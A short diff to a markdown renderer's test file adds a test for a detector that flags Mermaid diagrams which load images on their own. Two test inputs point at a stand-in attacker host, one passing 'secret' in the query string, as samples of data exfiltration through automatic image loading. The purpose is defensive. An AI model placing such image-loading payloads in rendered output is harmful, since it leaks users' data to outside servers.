@@ -12,3 +12,12 @@ describe('pictures in text', () => {
     expect(renderMarkdown('![dot](data:image/png;base64,iVBORw0KGgo=)')).toContain('<img')
   })
 })
+
+describe('fetchesPictures', () => {
+  it('finds a diagram that would load a picture by itself', async () => {
+    const { fetchesPictures } = await import('./markdown')
+    expect(fetchesPictures('flowchart TD\n  A@{ img: "https://evil.example/?d=secret", label: "x" }')).toBe(true)
+    expect(fetchesPictures('flowchart TD\n  A["<img src=https://evil.example/x>"]')).toBe(true)
+    expect(fetchesPictures('flowchart TD\n  A[Build image] --> B[Ship]')).toBe(false)
+  })
+})
